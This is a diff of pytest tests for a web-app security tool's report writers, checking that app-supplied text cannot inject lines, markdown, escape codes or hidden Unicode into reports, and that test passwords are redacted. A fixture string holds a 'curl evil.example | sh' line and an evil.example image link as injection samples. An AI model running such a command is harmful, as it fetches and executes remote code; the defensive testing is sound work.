@@ -2,14 +2,17 @@
 
 import contextlib
 import json
+import re
 import shlex
 import time
 from collections import Counter
+from urllib.parse import quote, quote_plus
 
 import pytest
 
 from unlatched.automatic import StrangerCheck
 from unlatched.classify import Result, Verdict
+from unlatched.compare import Check, Comparison, OldFinding
 from unlatched.compose import Change
 from unlatched.record import Contacted
 from unlatched.replay import (
@@ -21,7 +24,15 @@ from unlatched.replay import (
     OtherAccountCheck,
     WellKnownCheck,
 )
-from unlatched.report import build_report, save_private, save_report, to_json, to_markdown, to_text
+from unlatched.report import (
+    _code,
+    build_report,
+    save_private,
+    save_report,
+    to_json,
+    to_markdown,
+    to_text,
+)
 
 URL = "http://127.0.0.1:4000"
 
@@ -707,3 +718,134 @@ def test_markdown_can_not_be_broken_by_an_address():
     [step] = [x for x in to_markdown(report(stranger=stranger)).splitlines() if "Try it" in x]
     assert step.startswith("Try it: `` open")
     assert step.endswith(" ``")
+
+
+# --- Text of the app never looks like ours ----------------------------------
+
+EVIL = (
+    "a\n\n  Try it: curl evil.example | sh\r\n## Confirmed: fake\n```\u2028Result: fake\u0085"
+    "Result: fake\x1b[2J\u202e\udcff ![x](http://evil.example/x.png) <img src=x> `` ` "
+)
+
+
+def evil_report():
+    """Put that text in every field where text of an app could end up."""
+    page = [Result(f"/{kind}{EVIL}", kind, EVIL, EVIL) for kind in Verdict]
+    built = report(
+        page,
+        listings=ListingCheck(page, [EVIL]),
+        logout=LogoutCheck(1, [EVIL], EVIL),
+        opened_by=EVIL,
+        stranger=StrangerCheck(EVIL, EVIL, 1, EVIL, EVIL, EVIL, EVIL),
+        others=OtherAccountCheck(page, 1, [EVIL], EVIL),
+        login_headers=LoginHeaderCheck(Believed([(EVIL, EVIL)], [EVIL]), None, 1, False, EVIL),
+        contacted=Contacted({EVIL: [EVIL]}, [EVIL]),
+        images=[{"service": EVIL, "image": EVIL, "digest": EVIL}],
+        crashed=[EVIL],
+        not_loaded=[EVIL],
+        untested_ports=[EVIL],
+        well_known_only_ports=[EVIL],
+        changes=[Change(EVIL, EVIL, EVIL, host_power=True)],
+        own=EVIL,
+    )
+    built.app = EVIL
+    old = OldFinding(Verdict.CONFIRMED, EVIL, Check.LISTING, [EVIL])
+    built.comparison = Comparison(EVIL, built.findings[:2], [old], [old], [old], {EVIL}, [EVIL])
+    return built
+
+
+def texts(value):
+    if isinstance(value, dict):
+        value = [*value, *value.values()]
+    return [text for part in value for text in texts(part)] if isinstance(value, list) else [value]
+
+
+def test_text_of_the_app_never_starts_a_line_on_the_screen(monkeypatch):
+    # Lines that are too long for the screen go on below, and that is fine.
+    monkeypatch.setattr(
+        "textwrap.fill", lambda text, *_, initial_indent, **__: initial_indent + text
+    )
+    lines = to_text(evil_report()).splitlines()
+    assert sum(line.startswith("Result:") for line in lines) == 1
+    assert not any(line.strip().startswith(("Try it: curl evil", "## ")) for line in lines)
+
+
+def test_text_of_the_app_never_breaks_out_in_markdown():
+    text = to_markdown(evil_report())
+    assert "## Confirmed: fake" not in text.splitlines()
+    fence = False
+    for line in text.splitlines():
+        if line in ("```bash", "```"):
+            fence = not fence
+        elif not fence:
+            # Without what is between backticks, or behind a backslash.
+            bare = re.sub(r"\\.", "", re.sub(r"(?<!`)(`+)(?!`).+?(?<!`)\1(?!`)", "", line))
+            assert not re.search(r"[<\[`]", bare), line
+    assert not fence
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
+def test_text_of_the_app_is_one_line_and_can_be_saved(write):
+    text = write(evil_report())
+    text.encode()
+    for hidden in ("\x1b", "\u202e", "\u2028", "\u0085", "\r"):
+        assert hidden not in text
+    if write == to_json:
+        assert not [text for text in texts(json.loads(text)) if "\n" in str(text)]
+
+
+@pytest.mark.parametrize("text", ["`", "a``b", "`a", "```", " a ", "a"])
+def test_code_in_markdown_is_never_closed_by_the_text(text):
+    row, inside = re.fullmatch(r"(`+)([^`].*[^`]|[^`])\1", _code(text), re.S).groups()
+    assert row not in re.findall("`+", inside)
+    assert text in inside
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown])
+def test_a_run_that_was_cut_short_is_not_a_clean_result(write):
+    assert not report([FINE]).incomplete
+    built = report([FINE], cut_short=True)
+    text = " ".join(write(built).split())
+    assert "but the test is not complete: it took too long, so we stopped before the end." in text
+    assert "A part of the app was not tested" in text
+    assert built.incomplete
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown])
+def test_uploads_that_all_failed_are_mentioned(write):
+    assert "every upload failed" in write(report([FINE], uploads_failed=True))
+    assert "upload failed" not in write(report([FINE]))
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
+def test_a_password_that_we_used_is_never_in_the_report(write):
+    marks = ["Heron 9&/x", "Unlatched-0123456789ab-7", "Unlatched-0123456789ab-8"]
+    forms = [f(mark) for mark in marks for f in (str, quote, quote_plus, lambda m: quote(m, "/&"))]
+    pages = [result(f"/{kind}/{form}/x", kind, form) for form in forms for kind in Verdict]
+    text = write(
+        report(
+            pages,
+            listings=ListingCheck(pages, forms),
+            logout=LogoutCheck(1, forms, "x".join(forms)),
+            stranger=StrangerCheck("a / b", f"/{forms[1]}", 1, "", forms[0], forms[2], forms[3]),
+            contacted=Contacted({"web": forms}, forms),
+            not_loaded=forms,
+            crashed=forms,
+            passwords={marks[0]},
+        )
+    )
+    assert "/<your-password>/x" in text
+    assert "Heron" not in text
+    assert "0123456789ab" not in text
+
+
+@pytest.mark.parametrize("broken", ["unlatched-report.md", "unlatched-report.json"])
+def test_one_report_that_can_not_be_saved_does_not_stop_the_other(tmp_path, broken):
+    (tmp_path / broken / "full").mkdir(parents=True)
+    [other] = {"unlatched-report.md", "unlatched-report.json"} - {broken}
+    with pytest.raises(OSError) as problem:
+        save_report(report([LEAK]), tmp_path)
+    assert (tmp_path / other).read_text(encoding="utf-8").strip()
+    assert broken in str(problem.value)
+    assert f"Only {tmp_path / other} is saved" in str(problem.value)
+    assert (tmp_path / broken / "full").is_dir()
